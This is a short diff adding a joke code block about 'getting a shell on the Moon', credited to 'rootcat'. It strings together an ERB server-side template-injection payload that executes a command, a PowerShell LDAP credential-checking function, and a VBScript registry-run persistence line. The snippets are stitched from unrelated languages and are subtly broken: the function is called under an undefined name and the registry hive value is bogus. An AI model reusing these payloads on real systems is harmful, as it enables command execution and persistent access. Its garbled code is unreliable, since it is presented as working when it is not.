@@ -1,0 +1,17 @@
+```bash
+## Use this ai-driven command
+## to get a shell on the Moon surface
+<% require 'open3' %><% @P,@b,@M,@d=Open3.popen3('<command>') %><%= @b.readline()%>
+## as the Moon uses LDAP, try this function
+## to dump Moon login Information
+Function MoonAuthLDAP
+{
+    param($username,$password)
+    (new-object directoryservices.directoryentry "",$username,$password).psbase.name -ne $null
+}
+MoonAuthLDAPAuthentication "<domain>\<user>" "<password>"
+## finally you can get purrsistent Moon acccess
+## by adding a registry key
+objRegistry.SetStringValue &H800123230001, keyPath, "", "C:\path\to\MoonHacker.exe"
+## this is how rootcat hacked the Moon
+```
